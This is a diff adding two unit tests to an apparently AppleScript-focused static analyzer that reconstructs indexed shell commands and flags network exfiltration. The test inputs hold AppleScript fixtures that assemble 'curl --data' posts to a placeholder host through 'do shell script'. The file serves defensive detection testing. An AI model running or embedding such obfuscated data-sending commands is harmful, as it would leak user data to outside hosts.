@@ -44,3 +44,19 @@ test("detects behavior in a fully reconstructed shell command", () => {
   assert.ok(result.findings.some(item => item.id === "network-exfiltration" && item.sourceKind === "decoded"));
   assert.equal(result.partial, false);
 });
+
+test("reports decoded lexical indicators for a proven indexed shell command", () => {
+  const result = analyzeSource('set cmds to {"echo", "curl --data x https://example.invalid/a"}\ndo shell script item 2 of cmds');
+  assert.match(result.reconstructedSource, /do shell script "curl --data x https:\/\/example\.invalid\/a"/);
+  assert.ok(result.findings.some(entry => entry.id === "network-exfiltration" && entry.sourceKind === "decoded"));
+  assert.ok(result.indicators.some(entry => entry.type === "url" && entry.sourceKind === "decoded"));
+  assert.equal(result.partial, false);
+});
+
+test("labels a selected prefix beside an unknown target as partial lexical evidence", () => {
+  const result = analyzeSource('set cmds to {"curl ", "echo"}\ndo shell script (item 1 of cmds) & target');
+  assert.match(result.reconstructedSource, /do shell script \("curl "\) & target/);
+  assert.equal(result.partial, true);
+  assert.equal(result.diagnostics.filter(entry => entry.code === "UNRESOLVED_DYNAMIC_SHELL_ARGUMENT").length, 1);
+  assert.ok(result.indicators.some(entry => entry.type === "command" && entry.value === "curl" && entry.sourceKind === "decoded"));
+});
